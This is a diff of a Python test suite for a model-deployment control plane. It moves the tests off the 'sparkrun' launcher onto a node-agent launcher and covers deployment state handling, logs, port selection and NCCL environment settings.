+    store.save(old, dict(cluster_id="sparkrun_648b629fb11e", hosts=["192.168.11.13"], port=8100))
+
+    manager = make_manager(tmp_path, probe=FakeProbe(healthy_by_default=False))
+    asked: list[str] = []
+    manager.adapter.is_running = lambda wid, **kw: asked.append(wid)
+    assert manager.reconcile() == []
+
+    retired = manager.get("d-old")
+    assert retired.state is S.FAILED
+    assert "launched by sparkrun before derate's own launcher; derate cannot stop it." in retired.last_error
+    assert "On 192.168.11.13 run: docker rm -f sparkrun_648b629fb11e_solo" in retired.last_error
+    assert asked == [] and manager.adapter.stops == []
+    manager.close()
+
+
+def test_the_post_mortem_writes_every_rank_under_its_own_heading(tmp_path):
+    from backend.models.deploy.progress import BACKEND_LOG_MARK
+
+    manager = make_manager(tmp_path)
+    manager.adapter.post_mortems = {0: "head died", 1: "worker died"}
+    dep = manager.launch(fx.GPT_OSS_120B, fx.pp2_plan(), fx.fits(), "vllm", 65536, 256)
+    assert wait_for(lambda: manager.get(dep.deployment_id).state is S.READY)
+
+    record = manager._records[dep.deployment_id]
+    manager._post_mortem(record)
+    assert record.deployment.last_error.endswith(
+        BACKEND_LOG_MARK + "head died\n--- rank 1 on %s ---\nworker died" % fx.SPARK_02.address
+    )
+    manager.close()
+
+
+def test_a_launch_through_the_real_launcher_against_scripted_agents(tmp_path):
+    """End to end: the manager, the real `Launcher`, and node agents that
+    answer from a script. The node picks the port, the start posted to it is
+    the wire shape, the record keeps its handle, and a stop is a DELETE."""
+    registry = _ScriptedRegistry(fx.SPARK_01)
+    agent = FakeAgentClient(registry)
+    agent.script["GET spark-01 /agent/ports/free"] = (200, {"port": 8107})
+    probe = FakeProbe(healthy_by_default=False)
+    manager = DeploymentManager(
+        Launcher(registry, agent=agent), registry, state_dir=tmp_path, probe_fn=probe,
         autostart=False, ready_poll_interval_s=0.01, ready_timeout_s=5.0,
+        stop_confirm_timeout_s=1.0,
     )
-    adopted = second.reconcile()
+    try:
+        dep = manager.launch(fx.GPT_OSS_120B, fx.single_node_plan(), fx.fits(), "vllm", 4096, 8)
+        # The buffer while launching: the launcher's lines and the followed log.
+        assert wait_for(lambda: manager.log_tail(dep.deployment_id)["source"] == "buffer")
+        probe.healthy_by_default = True
+        assert wait_for(lambda: manager.get(dep.deployment_id).state is S.READY), (
+            manager.get(dep.deployment_id).last_error
+        )
 
-    assert [d.state for d in adopted] == [S.LAUNCHING]
-    assert "could not confirm" in second.get(deployment.deployment_id).last_error
-    second.close()
+        posted = agent.of("POST", r"^/agent/workloads$")
+        assert len(posted) == 1
+        start = WorkloadStart.from_dict(posted[0][3])
+        assert start.rank == 0 and start.port == 8107
+        handle = manager._records[dep.deployment_id].handle
+        assert handle["workload_id"] == start.workload_id
+        assert handle["port"] == 8107
+        assert manager.get(dep.deployment_id).backend_url.endswith(":8107/v1")
+        # Serving: nothing follows it, so the answer is read off the node.
+        answer = manager.log_tail(dep.deployment_id)
+        assert answer["source"] == "read"
+        assert answer["lines"] == ["log of rank 0 on spark-01"]
+
+        # The row is gone once the agent has removed the rank.
+        agent.script["GET spark-01 /agent/workloads/%s" % start.workload_id] = (
+            404, {"code": "unknown_workload"}
+        )
+        manager.stop(dep.deployment_id)
+        assert agent.of("DELETE", r"^/agent/workloads/%s$" % start.workload_id)
+        assert manager.get(dep.deployment_id).state is S.STOPPED
+        assert not manager.get(dep.deployment_id).last_error
+    finally:
+        manager.close()
 
 
 def test_a_relaunch_of_the_same_model_on_the_same_nodes_is_refused(tmp_path):
@@ -2503,7 +1979,7 @@ def test_store_survives_a_corrupt_record(tmp_path):
         "d-good", "m", fx.GPT_OSS_120B, fx.pp2_plan(), fx.fits(), "vllm",
         S.READY, "http://h:8100/v1", 4096, 8, 1.0, None,
     )
-    store.save(good, {"cluster_id": "sparkrun_1"})
+    store.save(good, {"workload_id": "dw-000000000001"})
     (tmp_path / "deployments" / "d-bad.json").write_text("{ this is not json")
     loaded = store.load_all()
     assert [d.deployment_id for d, _ in loaded] == ["d-good"]
@@ -2515,12 +1991,12 @@ def test_store_roundtrips_every_contract_field(tmp_path):
         "d-1", "gpt-oss-120b", fx.GPT_OSS_120B, fx.pp2_plan(), fx.wont_fit(), "sglang",
         S.DEGRADED, "http://h:8100/v1", 65536, 256, 1757193600.0, "some error",
     )
-    store.save(original, {"cluster_id": "sparkrun_abc", "hosts": ["a", "b"], "port": 8100})
+    store.save(original, {"workload_id": "dw-0000000000ab", "hosts": ["a", "b"], "port": 8100})
     (restored, handle), = store.load_all()
     assert restored == original
     assert restored.fit.reason == original.fit.reason
     assert restored.plan.rejected == original.plan.rejected
-    assert handle["cluster_id"] == "sparkrun_abc"
+    assert handle["workload_id"] == "dw-0000000000ab"
 
 
 def test_a_schema_v1_record_still_loads_after_modality_was_added(tmp_path):
@@ -2660,7 +2136,7 @@ def test_an_unconfirmed_stop_escalates_and_says_what_was_left_behind(tmp_path):
     assert manager.adapter.launches[0]  # sanity
     escalations = drain(manager.bus, ev.STOP_ESCALATED)
     assert escalations
-    assert escalations[0]["cluster_id"] in live.last_error
+    assert escalations[0]["workload_id"] in live.last_error
     assert fx.SPARK_01.address in escalations[0]["hosts"]
     manager.close()
 
@@ -2680,6 +2156,40 @@ def test_stopping_a_launch_in_flight_tears_it_down_rather_than_orphaning_it(tmp_
     assert "stop requested" in live.last_error
     assert manager.adapter.stops  # torn down, not orphaned
     assert not manager.adapter.running
+    manager.close()
+
+
+def test_a_stop_that_makes_the_engine_print_a_fatal_line_is_still_an_operator_stop(tmp_path):
+    """`docker stop` sends SIGTERM and the engine writes a traceback ending in
+    its own fatal marker. The ready-waiter reads that line within a poll and
+    used to fail the record as a crash -- `the backend died during startup:
+    ...` with the crash's reason -- while `stop()` was still inside
+    `adapter.stop`, and `gateway/restart.py` then relaunched what the
+    operator had just torn down. The intent is written before the launcher
+    is asked, and every path to FAILED reads it."""
+    probe = FakeProbe(healthy_by_default=False)
+    manager = make_manager(tmp_path, probe=probe, ready_timeout_s=600.0)
+    manager.adapter.stop_lines = [
+        "(EngineCore pid=350) ERROR Traceback (most recent call last):",
+        "(EngineCore pid=350) ERROR EngineCore failed to start.",
+    ]
+    manager.adapter.stop_delay = 0.2  # ten polls: the waiter sees the marker first
+    deployment = manager.launch(fx.QWEN3_30B_A3B, fx.single_node_plan(), fx.fits(), "vllm", 8192, 64)
+    assert wait_for(lambda: manager.adapter.running and manager.adapter.streams)
+    drain(manager.bus, ev.STATE_CHANGED)
+
+    manager.stop(deployment.deployment_id)
+
+    live = manager.get(deployment.deployment_id)
+    assert live.state is S.FAILED
+    assert live.last_error == ev.STOP_DURING_LAUNCH_ERROR, live.last_error
+    assert "EngineCore failed to start" not in live.last_error
+    failed = [e for e in drain(manager.bus, ev.STATE_CHANGED) if e["to"] == "failed"]
+    assert [e["reason"] for e in failed] == [ev.OPERATOR_STOP_REASON]
+    # The restart policy keys on exactly that reason (it imports the constant).
+    from backend.serving.gateway import restart as restart_module
+
+    assert restart_module.OPERATOR_STOP_REASON == ev.OPERATOR_STOP_REASON
     manager.close()
 
 
@@ -2712,38 +2222,6 @@ def test_concurrent_deployments_get_distinct_ports(tmp_path):
     assert wait_for(lambda: all(manager.get(d.deployment_id).state is S.READY for d in (a, b)))
     ports = {manager._records[d.deployment_id].handle["port"] for d in (a, b)}
     assert ports == {8100, 8101}
-    manager.close()
-
-
-def test_a_port_something_else_is_listening_on_is_skipped(tmp_path):
-    """The record counter is not the whole truth about a port.
-
-    It knows only what THIS control plane started, so a runtime somebody else
-    left running -- or one of ours orphaned by a restart that forgot it -- was
-    invisible, 8100 got handed out on top of it, and the launch adopted the
-    stranger as its own backend.
-    """
-    manager = make_manager(tmp_path, port_free_fn=lambda port: port not in (8100, 8101))
-    d = manager.launch(
-        fx.GPT_OSS_120B, fx.single_node_plan("spark-01"), fx.fits(), "vllm", 8192, 8
-    )
-    assert manager._records[d.deployment_id].handle["port"] == 8102
-    manager.close()
-
-
-def test_a_machine_with_no_free_port_still_gets_one(tmp_path):
-    """The bind check is an improvement on a guess, not a gate.
-
-    Refusing the launch outright would make a machine whose port scan comes
-    back full undeployable, on the strength of a check that cannot see the
-    remote node the plan actually places on. The identity probe is what
-    protects the deployment; this only makes the collision rarer.
-    """
-    manager = make_manager(tmp_path, port_free_fn=lambda port: False)
-    d = manager.launch(
-        fx.GPT_OSS_120B, fx.single_node_plan("spark-01"), fx.fits(), "vllm", 8192, 8
-    )
-    assert manager._records[d.deployment_id].handle["port"] == 8100
     manager.close()
 
 
@@ -2797,11 +2275,10 @@ def test_reconcile_retires_a_record_whose_port_holds_a_stranger(tmp_path):
 
     registry = FakeRegistry(fx.SPARK_01, fx.SPARK_02)
     second = DeploymentManager(
-        FakeAdapter(registry, recipe_dir=tmp_path / "recipes"),
+        FakeLauncher(registry),
         registry,
         state_dir=tmp_path,
         probe_fn=stranger,
-        port_free_fn=lambda port: True,
         autostart=False,
         ready_poll_interval_s=0.01,
         ready_timeout_s=1.0,
@@ -2884,7 +2361,7 @@ def test_unsubscribing_removes_the_subscriber():
 
 
 # ==========================================================================
-# Day 0 stub. Agent G codes against this before sparkrun is wired.
+# Day 0 stub. Agent G codes against this before a launcher is wired.
 # ==========================================================================
 
 
@@ -2944,9 +2421,9 @@ def test_stub_matches_the_real_manager_on_stopping_a_launch():
 def test_stub_renders_the_real_command():
     """The UI must not be developed against a fictional command line."""
     stub = StubDeploymentManager()
-    argv = stub.render_command(fx.pp2_plan(), fx.GPT_OSS_120B, "vllm", 65536, 512)
-    assert argv[:2] == ["sparkrun", "run"]
-    assert "--pp" in argv
+    preview = stub.preview_launch(fx.GPT_OSS_120B, fx.pp2_plan(), fx.fits(), "vllm", 65536, 512)
+    assert preview["argv"][:2] == ["vllm", "serve"]
+    assert "--pipeline-parallel-size" in preview["argv"]
     stub.close()
 
 
@@ -2960,160 +2437,6 @@ def test_stub_enforces_the_same_fsm():
         stub._transition(record, S.READY)
     assert stub.get(deployment.deployment_id).state is S.FAILED
     stub.close()
-
-
-# ==========================================================================
-# Real sparkrun. These are what "verified against real sparkrun flags" means.
-# ==========================================================================
-
-
-@needs_sparkrun
-def test_the_rendered_command_is_accepted_by_real_sparkrun(tmp_path):
-    """Render a PP=2 launch, write its recipe, and put it through sparkrun's
-    own dry run. Exercises argument parsing and recipe validation for real."""
-    adapter = SparkrunAdapter(
-        FakeRegistry(fx.SPARK_01, fx.SPARK_02), recipe_dir=tmp_path / "recipes"
-    )
-    sha = "0123456789abcdef0123456789abcdef01234567"
-    recipe = adapter.recipe_for(
-        fx.pp2_plan(), fx.GPT_OSS_120B, "vllm", 65536, 512,
-        runtime_api_key="f" * 64, revision=sha,
-    )
-    materialize(recipe)
-    argv = adapter.render_command(
-        fx.pp2_plan(), fx.GPT_OSS_120B, "vllm", 65536, 512, recipe=recipe
-    )
-    proc = subprocess.run(argv + ["--dry-run"], capture_output=True, text=True, timeout=180)
-    assert proc.returncode == 0, proc.stdout + proc.stderr
-
-    output = proc.stdout + proc.stderr
-    # The planner's decision actually reached the serve command. This is the
-    # assertion that catches a silently-dropped override.
-    assert "--pipeline-parallel-size 2" in output
-    assert "--tensor-parallel-size 1" in output
-    assert "--max-model-len 65536" in output
-    assert "--max-num-seqs 512" in output
-    assert "--served-model-name gpt-oss-120b" in output
-    assert "--port 8100" in output
-    # M7: the approved commit, for the weights, the remote code and the
-    # tokenizer alike.
-    assert "--revision %s --code-revision %s" % (sha, sha) in output
-    assert "--tokenizer-revision %s" % sha in output
-    # And the handle we track it by is parseable out of the output.
-    from backend.models.deploy.sparkrun import CLUSTER_ID_RE, HEAD_HOST_RE
-
-    assert CLUSTER_ID_RE.search(output)
-    assert HEAD_HOST_RE.search(output).group(1) == fx.SPARK_01.address
-
-
-def test_the_cluster_handle_is_read_from_every_sparkrun_that_prints_one():
-    """Hermetic, because the version installed here is not the only one.
-
-    The test above asks the sparkrun on THIS box, so it can only ever catch a
-    format change after somebody upgrades -- and the failure that change causes
-    is the worst kind. sparkrun 0.3.8 prints a two-segment id where 0.2.40
-    printed one; the expression anchored after the first segment matched
-    neither, so a launch whose containers were up on both hosts came back
-    "exited 0 but printed no cluster id", was recorded FAILED, and left a
-    workload running that nothing had a handle to stop.
-    """
-    from backend.models.deploy.sparkrun import CLUSTER_ID_RE
-
-    cases = {
-        # 0.2.40
-        "Cluster:   sparkrun_a76d4b9fdb7c": "sparkrun_a76d4b9fdb7c",
-        # 0.3.8, observed on a real two-node launch
-        "Cluster:   sparkrun_6579cd9ba54b79f5_1a209ee6d1e8": (
-            "sparkrun_6579cd9ba54b79f5_1a209ee6d1e8"
-        ),
-    }
-    for line, expected in cases.items():
-        match = CLUSTER_ID_RE.search(line)
-        assert match is not None, line
-        assert match.group(1) == expected
-        # The handle is also the container-name prefix `_local_container`
-        # filters on, so the whole thing has to come back, not a prefix of it.
-        assert ("%s_node_0" % expected).startswith(match.group(1) + "_")
-
-
-@needs_sparkrun
-def test_synthesized_recipes_validate_for_every_runtime(tmp_path):
-    from backend.models.deploy.flags import SUPPORTED_RUNTIMES
-
-    # Every runtime in the table, not a list typed here: a new one that writes
-    # a recipe sparkrun will not read is exactly what this test is for, and it
-    # can only catch it if it is asked about it.
-    for runtime in SUPPORTED_RUNTIMES:
-        adapter = SparkrunAdapter(
-            FakeRegistry(fx.SPARK_01, fx.SPARK_02), recipe_dir=tmp_path / runtime
-        )
-        # tts is a single process; a two-rank plan is not something it would
-        # ever be launched with (deploy/flags.py::sharding_refusal).
-        plan = fx.single_node_plan() if runtime == "tts" else fx.pp2_plan()
-        shape = fx.AUDIO8_TTS_0_6B if runtime == "tts" else fx.GPT_OSS_120B
-        recipe = adapter.recipe_for(
-            plan, shape, runtime, 32768, 256,
-            runtime_api_key="f" * 64, revision="0123456789abcdef0123456789abcdef01234567",
-        )
-        assert "executor_config:" in recipe.content
-        path = materialize(recipe)
-        proc = subprocess.run(
-            ["sparkrun", "recipe", "validate", str(path)],
-            capture_output=True, text=True, timeout=120,
-        )
-        assert proc.returncode == 0, "%s: %s" % (runtime, proc.stdout + proc.stderr)
-
-
-@needs_sparkrun
-def test_we_can_still_talk_to_the_sparkrun_we_verified_against():
-    from backend.models.deploy.flags import SPARKRUN_VERIFIED_VERSION
-
-    version = SparkrunAdapter().version()
-    assert version, "sparkrun --version returned nothing"
-    if version != SPARKRUN_VERIFIED_VERSION:
-        pytest.skip(
-            "sparkrun %s installed, flags verified against %s; re-verify "
-            "derate/core/backend/models/deploy/flags.py" % (version, SPARKRUN_VERIFIED_VERSION)
-        )
-
-
-def test_missing_sparkrun_fails_with_an_actionable_message(tmp_path):
-    """No silent fallback to launching vLLM by hand."""
-    adapter = SparkrunAdapter(recipe_dir=tmp_path, binary="sparkrun-does-not-exist")
-    assert adapter.available() is False
-    with pytest.raises(SparkrunNotInstalled) as excinfo:
-        adapter.require()
-    message = str(excinfo.value)
-    assert "uv tool install sparkrun" in message
-    assert "will not launch vLLM" in message
-
-    manager = DeploymentManager(
-        adapter, FakeRegistry(fx.SPARK_01), state_dir=tmp_path, autostart=False
-    )
-    with pytest.raises(SparkrunNotInstalled):
-        manager.launch(fx.GPT_OSS_120B, fx.pp2_plan(), fx.fits(), "vllm", 65536, 256)
-    assert manager.list() == []
-
-
-def test_check_job_survives_a_missing_sparkrun(tmp_path):
-    """Reconcile must not blow up when sparkrun is absent.
-
-    M-16, the ``available()`` branch: this used to assert ``running is
-    False``, i.e. "confirmed not running". That conflated "this process
-    cannot find the sparkrun binary right now" with "the workload is
-    definitely gone" -- the exact bug M-16 flags for the TIMEOUT branch,
-    just reached a different way (a control plane that restarts into an
-    environment temporarily missing the binary would retire every live
-    deployment it could not also reach over HTTP). ``running`` must be
-    None: absence of evidence, not evidence of absence. See
-    test_reconcile_does_not_retire_a_deployment_when_sparkrun_is_unavailable
-    below for the same fix exercised through reconcile().
-    """
-    adapter = SparkrunAdapter(recipe_dir=tmp_path, binary="sparkrun-does-not-exist")
-    result = adapter.check_job("sparkrun_abc")
-    assert result["running"] is None
-    assert "install" in result["error"].lower()
-    assert adapter.is_running("sparkrun_abc") is None
 
 
 # ==========================================================================
@@ -3232,29 +2555,22 @@ def test_dockerfile_ships_one_image_with_the_required_shape():
     assert "DERATE_JOIN" in dockerfile
 
 
-def test_the_image_installs_the_binaries_sparkrun_shells_out_to():
+def test_the_image_installs_the_binaries_the_node_shells_out_to():
     """A missing binary is a traceback about subprocess, not about a package.
 
-    sparkrun's recipe registry is a git clone and RegistryManager runs the
-    binary itself -- ensure_initialized() -> update() -> _clone_or_pull() ->
-    subprocess.run(["git", ...]) -- so an image without git dies with
-    FileNotFoundError: 'git' on every launch, before it has read a recipe.
     That failure is invisible from a checkout, where the developer's machine
-    has git and the registry is already cloned, which is why it is asserted
-    against the image rather than left to the first launch to find. Whole
-    lines, not substrings: "git" is inside the image.source label.
+    has everything, which is why it is asserted against the image rather than
+    left to the first launch to find. Whole lines, not substrings: "git" is
+    inside the image.source label. `openssh-client` is for the `ib_write_bw`
+    and nccl-tests link rungs (`links/runner.py`), `iproute2` for
+    `host.local_interface_for`; the launcher itself needs only the docker CLI.
     """
     directives = _uncommented((REPO / "Dockerfile").read_text())
     installed = {line.strip().rstrip("\\").strip() for line in directives.splitlines()}
-    # rsync and nc: on a cluster launch whose head is this machine sparkrun
-    # runs its weight sync and its master-port probe (`nc -z localhost 25000`)
-    # locally. Without nc the launch failed "Head node failed to become ready"
-    # with vLLM listening on the port (d-22aba66e, 2026-12-02).
-    for package in ("git", "openssh-client", "iproute2", "curl", "ca-certificates",
-                    "rsync", "netcat-openbsd"):
+    for package in ("openssh-client", "iproute2", "curl", "ca-certificates"):
         assert package in installed, package
 
-    # The docker CLI is the other one sparkrun execs, and it is NOT apt's
+    # The docker CLI is the one binary the launcher execs, and it is NOT apt's
     # docker.io: that is 128 MB installed and most of it is the daemon and
     # containerd, which this image must never start. One static client binary,
     # from a pinned URL -- unpinned, the image could not be rebuilt.
@@ -3266,63 +2582,9 @@ def test_the_image_installs_the_binaries_sparkrun_shells_out_to():
     assert "x86_64" in directives and "aarch64" in directives
 
 
-def test_the_vllm_recipe_asks_for_the_kv_cache_the_plan_costed(tmp_path):
-    """The number the fit gate approved, handed to the runtime by name.
-
-    vLLM's own sizing is `device total x utilization` minus the DEVICE's
-    free-memory drop across its profiling -- a number about whatever else is
-    on the box. A neighbour allocating in that window is billed here until the
-    budget goes negative ("No available memory for the cache blocks"); one
-    releasing trips an assert ("Error in memory profiling"). Given this flag,
-    determine_available_memory returns the figure and reaches neither.
-    """
-    from backend.models.deploy.recipes import synthesize
-
-    spec = synthesize(
-        fx.QWEN3_30B_A3B, fx.single_node_plan(), "vllm", 8192, 64, "m",
-        port=8100, gpu_memory_utilization=0.42,
-        kv_cache_memory_bytes=17 * fx.GIB, recipe_dir=tmp_path,
-    )
-
-    assert "kv_cache_memory_bytes: %d" % (17 * fx.GIB) in spec.content
-    assert "--kv-cache-memory-bytes {kv_cache_memory_bytes}" in spec.content
-    # The share still goes too: it is what the runtime's startup free-memory
-    # check reads, and that check is the one that fails fast on a full box.
-    assert "--gpu-memory-utilization {gpu_memory_utilization}" in spec.content
-
-
-def test_no_budget_renders_exactly_what_it_always_did(tmp_path):
-    """Absent, the runtime sizes its own cache as before. An embedding model
-    has no KV cache at all, and a zero here would be a request for none."""
-    from backend.models.deploy.recipes import synthesize
-
-    spec = synthesize(
-        fx.QWEN3_30B_A3B, fx.single_node_plan(), "vllm", 8192, 64, "m",
-        port=8100, gpu_memory_utilization=0.42, recipe_dir=tmp_path,
-    )
-
-    assert "kv-cache-memory" not in spec.content
-    assert "kv_cache_memory_bytes" not in spec.content
-
-
-def test_a_runtime_that_cannot_be_told_its_kv_size_is_not_told(tmp_path):
-    """sglang has no such flag, and the tts server is derate's own. A knob
-    invented for one runtime must not appear in another's command line."""
-    from backend.models.deploy.recipes import synthesize
-
-    for runtime in ("sglang", "tts"):
-        spec = synthesize(
-            fx.QWEN3_30B_A3B, fx.single_node_plan(), runtime, 8192, 64, "m",
-            port=8100, gpu_memory_utilization=0.42,
-            kv_cache_memory_bytes=17 * fx.GIB, recipe_dir=tmp_path,
-        )
-        assert "kv-cache-memory" not in spec.content, runtime
-        assert "kv_cache_memory_bytes" not in spec.content, runtime
-
-
 def test_the_manager_hands_the_runtime_the_fit_gates_own_number(tmp_path):
     """End to end: what the gate budgeted, plus the launch margin, is what the
-    recipe asks for -- see DeploymentManager.KV_CACHE_LAUNCH_MARGIN_BYTES."""
+    command asks for -- see DeploymentManager.KV_CACHE_LAUNCH_MARGIN_BYTES."""
     fit = fx.fits()
     fit.breakdown.kv_cache = 9 * fx.GIB
     manager = make_manager(tmp_path, probe=FakeProbe())
@@ -3330,9 +2592,10 @@ def test_the_manager_hands_the_runtime_the_fit_gates_own_number(tmp_path):
     dep = manager.launch(fx.QWEN3_30B_A3B, fx.single_node_plan(), fit, "vllm", 8192, 64)
     assert wait_for(lambda: manager.get(dep.deployment_id).state is S.READY)
 
-    assert manager.adapter.recipes, "no recipe was rendered"
+    assert manager.adapter.launches, "no command was rendered"
     expected = 9 * fx.GIB + DeploymentManager.KV_CACHE_LAUNCH_MARGIN_BYTES
-    assert "kv_cache_memory_bytes: %d" % expected in manager.adapter.recipes[-1]
+    argv = manager.adapter.launches[-1]
+    assert argv[argv.index("--kv-cache-memory-bytes") + 1] == str(expected)
 
 
 def test_a_model_with_no_kv_cache_asks_for_nothing(tmp_path):
@@ -3468,9 +2731,9 @@ def test_a_failed_launch_keeps_its_log_where_the_next_attempt_cannot_reach_it(tm
 
     The lines are in a per-deployment buffer in memory, and a retry is a new
     deployment with its own -- so the retry does not overwrite them, a restart
-    does. The runtime's own copy is worse off: a solo launch writes
-    /tmp/sparkrun_serve.log inside a container the relaunch reuses by name, so
-    attempt N's traceback is truncated away by attempt N+1.
+    does. The runtime's own copy is worse off: the container's log is kept on
+    the node and a relaunch under the same name starts a new one, so attempt
+    N's traceback is out of reach once attempt N+1 is up.
 
     Both happened here on the same afternoon. The cause of a real failure --
     `No available memory for the cache blocks` -- was read once out of the
@@ -3529,48 +2792,6 @@ def test_the_kept_log_is_what_log_tail_answers_once_the_buffer_is_gone(tmp_path)
     assert any("No available memory" in line for line in answer["lines"]), answer
 
 
-def test_a_slow_serving_snapshot_cannot_resurrect_the_file_the_archive_ate(tmp_path):
-    """The snapshot thread must not outlive the failure it raced.
-
-    `_snapshot_serving_log` runs in its own thread and its read takes real
-    time -- a `docker exec` against the node. So a deployment can reach FAILED
-    while that read is in flight, AFTER `_archive_log` has folded the snapshot
-    into the archive and deleted it. Writing then puts the file back, and
-    `log_tail` prefers a snapshot over an archive, so the post-mortem silently
-    reverts to the rolling serving log.
-
-    Found by making the read slower: the previous implementation polled
-    `sparkrun logs`, which returned instantly from the fake, and the race
-    simply never opened wide enough to see.
-    """
-    from backend.models.deploy.manager import FAILED_LOG_DIR
-
-    probe = FakeProbe()
-    manager = make_manager(tmp_path, probe=probe, poll_interval_s=0.01)
-    dep = manager.launch(
-        fx.QWEN3_30B_A3B, fx.single_node_plan(), fx.fits(), "vllm", 8192, 64
-    )
-    assert wait_for(lambda: manager.get(dep.deployment_id).state is S.READY)
-    manager.adapter.log_tail = "INFO nominal: serving at 40 tok/s"
-    probe.kill(dep.backend_url)
-    manager.tick()
-    manager.tick()
-    assert wait_for(lambda: manager.get(dep.deployment_id).state is S.FAILED)
-    assert wait_for((tmp_path / FAILED_LOG_DIR / ("%s.log" % dep.deployment_id)).exists)
-
-    # The snapshot thread, arriving late with what the backend said while it
-    # was still healthy.
-    record = manager._records[dep.deployment_id]
-    manager._snapshot_serving_log(record)
-
-    snapshot = manager.serving_log_dir / ("%s.log" % dep.deployment_id)
-    assert not snapshot.exists(), "a terminal deployment kept no serving snapshot"
-
-    manager._records[dep.deployment_id].log_lines.clear()
-    answer = manager.log_tail(dep.deployment_id)
-    assert answer["source"] == "archive", answer
-
-
 # -- NCCL, which nothing configured at all until 2026-09-11
 
 
@@ -3594,8 +2815,8 @@ def test_a_measured_record_reaches_the_launch_without_anyone_asking(tmp_path, mo
     manager = make_manager(tmp_path)
     monkeypatch.delenv("DERATE_NCCL_ENV", raising=False)
     manager.launch(fx.QWEN3_30B_A3B, fx.pp2_plan(), fx.fits(), "vllm", 8192, 1)
-    assert wait_for(lambda: manager.adapter.recipes)
-    assert "NCCL_MAX_NCHANNELS: 2" in manager.adapter.recipes[0]
+    assert wait_for(lambda: manager.adapter.starts)
+    assert ("NCCL_MAX_NCHANNELS", "2") in manager.adapter.starts[0][0].env
 
 
 def test_prefill_heavy_traffic_bumps_the_setting_at_the_next_launch(tmp_path, monkeypatch):
@@ -3631,8 +2852,8 @@ def test_prefill_heavy_traffic_bumps_the_setting_at_the_next_launch(tmp_path, mo
     manager = make_manager(tmp_path)
     manager.launch(fx.QWEN3_30B_A3B, fx.pp2_plan(), fx.fits(), "vllm", 8192, 1,
                    served_name="summary")
-    assert wait_for(lambda: manager.adapter.recipes)
-    assert "NCCL_MAX_NCHANNELS: 4" in manager.adapter.recipes[0], (
+    assert wait_for(lambda: manager.adapter.starts)
+    assert ("NCCL_MAX_NCHANNELS", "4") in manager.adapter.starts[0][0].env, (
         "prefill-dominated traffic should take the bulk winner"
     )
 
@@ -3664,8 +2885,8 @@ def test_interactive_traffic_keeps_the_setting_that_regresses_nothing(tmp_path, 
     manager = make_manager(tmp_path)
     manager.launch(fx.QWEN3_30B_A3B, fx.pp2_plan(), fx.fits(), "vllm", 8192, 1,
                    served_name="chat")
-    assert wait_for(lambda: manager.adapter.recipes)
-    assert "NCCL_MAX_NCHANNELS: 2" in manager.adapter.recipes[0]
+    assert wait_for(lambda: manager.adapter.starts)
+    assert ("NCCL_MAX_NCHANNELS", "2") in manager.adapter.starts[0][0].env
 
 
 def test_the_operator_setting_wins_over_the_record(tmp_path, monkeypatch):
@@ -3687,8 +2908,8 @@ def test_the_operator_setting_wins_over_the_record(tmp_path, monkeypatch):
     monkeypatch.setenv("DERATE_NCCL_ENV", "NCCL_MAX_NCHANNELS=8")
     manager = make_manager(tmp_path)
     manager.launch(fx.QWEN3_30B_A3B, fx.pp2_plan(), fx.fits(), "vllm", 8192, 1)
-    assert wait_for(lambda: manager.adapter.recipes)
-    assert "NCCL_MAX_NCHANNELS: 8" in manager.adapter.recipes[0]
+    assert wait_for(lambda: manager.adapter.starts)
+    assert ("NCCL_MAX_NCHANNELS", "8") in manager.adapter.starts[0][0].env
 
 
 def test_an_unmeasured_pair_launches_exactly_as_it_always_did(tmp_path, monkeypatch):
@@ -3701,25 +2922,25 @@ def test_an_unmeasured_pair_launches_exactly_as_it_always_did(tmp_path, monkeypa
     monkeypatch.delenv("DERATE_NCCL_ENV", raising=False)
     manager = make_manager(tmp_path)
     manager.launch(fx.QWEN3_30B_A3B, fx.pp2_plan(), fx.fits(), "vllm", 8192, 1)
-    assert wait_for(lambda: manager.adapter.recipes)
-    assert "NCCL_" not in manager.adapter.recipes[0]
+    assert wait_for(lambda: manager.adapter.starts)
+    assert not any(name.startswith("NCCL_MAX") for name, _ in manager.adapter.starts[0][0].env)
 
 
-def test_nccl_settings_reach_the_recipe_env_block(tmp_path, monkeypatch):
-    """The env: block is derate's ONE channel into the container -- the recipe
-    format has no volumes: key -- and it is how VLLM_CACHE_ROOT already gets
-    in. A tensor-parallel decode step pays dozens of collectives of a few KB
-    each, so per-collective overhead is essentially the whole wire cost, and
-    until now nothing in derate/core/backend/ set a single NCCL variable."""
+def test_nccl_settings_reach_the_containers_env(tmp_path, monkeypatch):
+    """The container's env is derate's ONE channel into the engine's process,
+    and it is how VLLM_CACHE_ROOT already gets in. A tensor-parallel decode
+    step pays dozens of collectives of a few KB each, so per-collective
+    overhead is essentially the whole wire cost, and until 2026-09-11 nothing
+    in derate/core/backend/ set a single NCCL variable."""
     monkeypatch.setenv("DERATE_NCCL_ENV", "NCCL_PROTO=LL,NCCL_MIN_NCHANNELS=2")
     manager = make_manager(tmp_path)
     manager.launch(fx.QWEN3_30B_A3B, fx.pp2_plan(), fx.fits(), "vllm", 8192, 1)
-    assert wait_for(lambda: manager.adapter.recipes)
-    body = manager.adapter.recipes[0]
-    assert "NCCL_PROTO: LL" in body
-    assert "NCCL_MIN_NCHANNELS: 2" in body
+    assert wait_for(lambda: manager.adapter.starts)
+    env = dict(manager.adapter.starts[0][0].env)
+    assert env["NCCL_PROTO"] == "LL"
+    assert env["NCCL_MIN_NCHANNELS"] == "2"
     # ...beside the cache root, not instead of it.
-    assert "VLLM_CACHE_ROOT" in body
+    assert "VLLM_CACHE_ROOT" in env
 
 
 def test_a_single_rank_launch_is_told_no_nccl_settings(tmp_path, monkeypatch):
@@ -3729,8 +2950,8 @@ def test_a_single_rank_launch_is_told_no_nccl_settings(tmp_path, monkeypatch):
     monkeypatch.setenv("DERATE_NCCL_ENV", "NCCL_PROTO=LL")
     manager = make_manager(tmp_path)
     manager.launch(fx.QWEN3_30B_A3B, fx.single_node_plan(), fx.fits(), "vllm", 8192, 1)
-    assert wait_for(lambda: manager.adapter.recipes)
-    assert "NCCL_PROTO" not in manager.adapter.recipes[0]
+    assert wait_for(lambda: manager.adapter.starts)
+    assert "NCCL_PROTO" not in dict(manager.adapter.starts[0][0].env)
 
 
 def test_a_variable_this_nccl_does_not_read_refuses_the_launch(tmp_path, monkeypatch):
@@ -3752,7 +2973,7 @@ def test_the_tunable_table_is_the_images_own(tmp_path):
     """Read off libnccl.so.2's string table, not a changelog -- the same
     evidence rule VLLM_KV_CACHE_DTYPES follows. The small-message knobs are
     the ones derate's regime turns on, so their absence would be the bug."""
-    from backend.models.deploy.flags import NCCL_TUNABLES
